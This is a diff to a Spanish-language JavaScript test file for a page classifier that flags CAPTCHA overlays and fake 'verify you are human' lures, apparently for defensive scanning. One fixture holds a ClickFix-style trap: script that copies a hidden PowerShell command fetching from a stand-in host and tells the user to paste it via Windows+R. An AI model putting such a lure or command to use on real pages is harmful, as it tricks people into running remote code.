@@ -33,6 +33,14 @@ describe('leerPagina', () => {
     assert.equal(leer('<a href="https://t.me/canal">Telegram</a>').manda_a_bot, false)
   })
 
+  test('un control que tapa la página', () => {
+    assert.equal(leer('<title>Verificación</title><p>Un segundo</p><script src="https://challenges.cloudflare.com/turnstile/v0/api.js"></script>').control, true)
+    assert.equal(leer('<p>Confirmá</p><script src="https://www.google.com/recaptcha/api.js?onload=ya&render=explicit"></script>').control, true)
+    assert.equal(leer('<p>Hola</p><script src="https://www.google.com/recaptcha/api.js?render=6LcAbCdEf"></script>').control, false)
+    assert.equal(leer('<input type="password"><script src="https://challenges.cloudflare.com/turnstile/v0/api.js"></script>').control, false)
+    assert.equal(leer(`<p>${'Turnos y consultas. '.repeat(20)}</p><script src="https://js.hcaptcha.com/1/api.js"></script>`).control, false)
+  })
+
   test('te hace pegar una orden en la computadora', () => {
     const trampa = leer('<h1>Verificá que no sos un robot</h1><p>Apretá Windows + R, después Ctrl + V y Enter</p><script>navigator.clipboard.writeText("powershell -w hidden iwr https://x.example.net")</script>')
     assert.equal(trampa.pega_orden, true)
